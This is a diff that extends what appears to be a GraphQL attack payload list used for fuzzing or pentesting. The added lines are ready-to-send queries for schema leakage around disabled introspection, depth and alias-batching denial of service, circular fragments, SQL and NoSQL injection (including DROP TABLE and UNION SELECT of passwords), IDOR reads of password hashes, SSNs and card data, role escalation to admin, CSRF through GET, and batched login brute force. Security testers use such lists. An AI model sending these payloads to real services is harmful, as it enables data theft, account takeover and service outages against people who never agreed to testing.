@@ -116,3 +116,48 @@ fragment f on Query { __typename } query { ...f ...f ...f }
 { __schema @skip(if:false) { types { name } } }
 # hassas alan keşfi (union/interface)
 { me { ... on Admin { secretKey } ... on User { passwordHash } } }
+
+# ── FIELD SUGGESTION / SCHEMA LEAK (introspection disabled bypass) ──
+{ user { ide } }
+{ usr }
+{ __typename }
+query { __typename @skip(if: false) }
+{ user { id nam } }
+{ node(id: "1") { __typename } }
+
+# ── DEEP RECURSION / DEPTH-BASED DoS ──
+query { a: __schema { types { fields { type { fields { type { fields { name } } } } } } } }
+{ posts { author { posts { author { posts { author { id } } } } } } }
+{ me { friends { friends { friends { friends { friends { id } } } } } } }
+
+# ── ALIAS-BASED BATCHING DoS (resource exhaustion) ──
+query { a1:__typename a2:__typename a3:__typename a4:__typename a5:__typename a6:__typename a7:__typename a8:__typename }
+mutation { l1:login(u:"a",p:"a"){t} l2:login(u:"a",p:"b"){t} l3:login(u:"a",p:"c"){t} }
+
+# ── DIRECTIVE OVERLOAD / CIRCULAR FRAGMENT ──
+query { __typename @aa @aa @aa @aa @aa @aa @aa @aa @aa @aa }
+fragment A on Query { ...B } fragment B on Query { ...A } query { ...A }
+
+# ── INJECTION INTO RESOLVER ARGS (SQLi/NoSQLi through GraphQL) ──
+{ user(id: "1 OR 1=1") { id email } }
+{ user(id: "1' OR '1'='1") { id } }
+{ users(filter: "{\"$gt\":\"\"}") { id } }
+{ search(q: "'; DROP TABLE users;--") { id } }
+{ product(id: "1 UNION SELECT username,password FROM users") { name } }
+
+# ── IDOR / BOLA VIA GRAPHQL ──
+{ user(id: 1) { email passwordHash ssn } }
+{ node(id: "VXNlcjox") { ... on User { email } } }
+{ order(id: 1000) { total items creditCard } }
+mutation { updateUser(id: 2, input: {role: "admin"}) { id role } }
+
+# ── CSRF / STATE-CHANGING GET ──
+query { deleteAccount(confirm: true) }
+query mutation { logout }
+
+# ── AUTH / RATE-LIMIT BYPASS ──
+mutation { requestReset(email: "victim@target.com") }
+mutation ($a:String!,$b:String!){ a:login(u:$a,p:$b){token} }
+
+# ── INTROSPECTION FULL DUMP (deep) ──
+{ __schema { queryType { name } mutationType { name } subscriptionType { name } types { ...F } directives { name args { ...I } } } } fragment F on __Type { kind name fields(includeDeprecated:true){ name args{...I} type{...T} } } fragment I on __InputValue { name type{...T} } fragment T on __Type { kind name ofType { kind name ofType { kind name } } }
